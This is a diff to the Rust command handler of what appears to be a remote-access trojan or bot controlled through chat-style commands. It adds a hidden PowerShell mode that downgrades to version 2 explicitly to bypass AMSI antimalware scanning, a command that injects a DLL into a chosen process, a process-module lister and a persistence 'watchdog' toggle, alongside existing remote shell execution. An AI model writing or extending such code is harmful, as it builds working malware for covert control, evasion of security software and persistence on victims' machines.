@@ -62,15 +62,20 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
         "shell" => out = cmd::run_shell(arg),
         "cmd" => out = cmd::run_cmd(arg),
         "exec" => out = cmd::run(arg),
-        "psh" => {
-            let v = vec![
+        "psh" | "psh2" => {
+            let mut v = vec![
                 "powershell".to_string(),
                 "-nop".into(),
                 "-w".into(),
                 "hidden".into(),
-                "-c".into(),
-                arg.to_string(),
             ];
+            if name == "psh2" {
+                // PSv2 has no AMSI at all
+                v.push("-v".into());
+                v.push("2".into());
+            }
+            v.push("-c".into());
+            v.push(arg.to_string());
             let (code, so, se, to, trunc) = cmd::run_process(&v);
             out.text = String::from_utf8_lossy(&so).into_owned();
             if !se.is_empty() {
@@ -111,6 +116,37 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
             } else {
                 format!("removed: {}", removed.join(", "))
             };
+        }
+        "inject" => {
+            let mut it = arg.split_whitespace();
+            let pid = it.next().and_then(|v| v.parse::<u32>().ok());
+            let dll = it.next();
+            out.text = match (pid, dll) {
+                (Some(p), Some(d)) => match os::inject::inject(p, std::path::Path::new(d)) {
+                    Ok(base) => format!("loaded at {base:#x}"),
+                    Err(e) => format!("inject: {e}"),
+                },
+                _ => "usage: !inject <pid> <dll path>".into(),
+            };
+        }
+        "mods" => {
+            out.text = match arg.trim().parse::<u32>() {
+                Ok(p) => os::inject::modules(p),
+                Err(_) => "usage: !mods <pid>".into(),
+            };
+        }
+        "watchdog" => {
+            let on = match arg {
+                "on" => true,
+                "off" => false,
+                _ => !os::persist::watchdog_on(),
+            };
+            let ok = os::persist::watchdog(on);
+            out.text = format!(
+                "watchdog {} ({})",
+                if on { "on" } else { "off" },
+                if ok { "ok" } else { "failed" }
+            );
         }
         "defender" => {
             let root = os::state::state_dir().display().to_string();
